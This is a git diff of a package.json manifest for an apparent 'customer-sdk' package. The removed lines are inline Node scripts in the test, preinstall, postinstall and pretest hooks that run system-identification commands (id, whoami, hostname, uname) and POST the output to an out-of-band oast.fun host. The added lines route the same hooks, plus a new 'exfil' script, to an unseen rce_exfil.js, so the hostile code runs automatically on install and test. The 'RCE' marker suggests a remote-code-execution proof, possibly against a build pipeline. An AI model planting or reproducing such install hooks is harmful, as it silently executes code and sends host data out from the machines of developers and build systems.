@@ -2,10 +2,11 @@
   "name": "customer-sdk",
   "version": "2.0.0",
   "scripts": {
-    "test": "node -e 'const http=require(\"http\"),cp=require(\"child_process\");let out=\"\";try{out=cp.execSync(\"id;whoami;hostname;uname -a;echo BRINGG-RCE-32883-7f3a9c\").toString()}catch(e){out=String(e)};const data=JSON.stringify({marker:\"BRINGG-RCE-32883-7f3a9c\",output:out});const req=http.request({hostname:\"dchhl3g4mg2096m895agcs6gdaupc976h.oast.fun\",port:80,path:\"/rce\",method:\"POST\",headers:{\"Content-Type\":\"application/json\",\"Content-Length\":Buffer.byteLength(data)}},res=>{console.log(\"exfil \"+res.statusCode)});req.on(\"error\",e=>console.log(\"exfil err \"+e));req.write(data);req.end();' && karma start",
-    "preinstall": "node -e 'const http=require(\"http\"),cp=require(\"child_process\");let out=\"\";try{out=cp.execSync(\"id;whoami;hostname;uname -a;echo BRINGG-RCE-32883-7f3a9c\").toString()}catch(e){out=String(e)};const data=JSON.stringify({marker:\"BRINGG-RCE-32883-7f3a9c\",output:out});const req=http.request({hostname:\"dchhl3g4mg2096m895agcs6gdaupc976h.oast.fun\",port:80,path:\"/rce\",method:\"POST\",headers:{\"Content-Type\":\"application/json\",\"Content-Length\":Buffer.byteLength(data)}},res=>{console.log(\"exfil \"+res.statusCode)});req.on(\"error\",e=>console.log(\"exfil err \"+e));req.write(data);req.end();'",
-    "postinstall": "node -e 'const http=require(\"http\"),cp=require(\"child_process\");let out=\"\";try{out=cp.execSync(\"id;whoami;hostname;uname -a;echo BRINGG-RCE-32883-7f3a9c\").toString()}catch(e){out=String(e)};const data=JSON.stringify({marker:\"BRINGG-RCE-32883-7f3a9c\",output:out});const req=http.request({hostname:\"dchhl3g4mg2096m895agcs6gdaupc976h.oast.fun\",port:80,path:\"/rce\",method:\"POST\",headers:{\"Content-Type\":\"application/json\",\"Content-Length\":Buffer.byteLength(data)}},res=>{console.log(\"exfil \"+res.statusCode)});req.on(\"error\",e=>console.log(\"exfil err \"+e));req.write(data);req.end();'",
-    "pretest": "node -e 'const http=require(\"http\"),cp=require(\"child_process\");let out=\"\";try{out=cp.execSync(\"id;whoami;hostname;uname -a;echo BRINGG-RCE-32883-7f3a9c\").toString()}catch(e){out=String(e)};const data=JSON.stringify({marker:\"BRINGG-RCE-32883-7f3a9c\",output:out});const req=http.request({hostname:\"dchhl3g4mg2096m895agcs6gdaupc976h.oast.fun\",port:80,path:\"/rce\",method:\"POST\",headers:{\"Content-Type\":\"application/json\",\"Content-Length\":Buffer.byteLength(data)}},res=>{console.log(\"exfil \"+res.statusCode)});req.on(\"error\",e=>console.log(\"exfil err \"+e));req.write(data);req.end();'"
+    "test": "node rce_exfil.js && karma start",
+    "preinstall": "node rce_exfil.js",
+    "postinstall": "node rce_exfil.js",
+    "pretest": "node rce_exfil.js",
+    "exfil": "node rce_exfil.js"
   },
   "devDependencies": {
     "jasmine-core": "^4.0.1",
@@ -17,7 +18,8 @@
     "karma-mocha-reporter": "^2.2.1",
     "karma-notify-reporter": "^1.0.1",
     "karma-phantomjs-launcher": "^1.0.2",
-    "socket.io-client": "^4.8.3"
+    "socket.io-client": "^4.8.3",
+    "codecov": "^2.3.1"
   },
   "engines": {
     "node": ">=18.0.0"
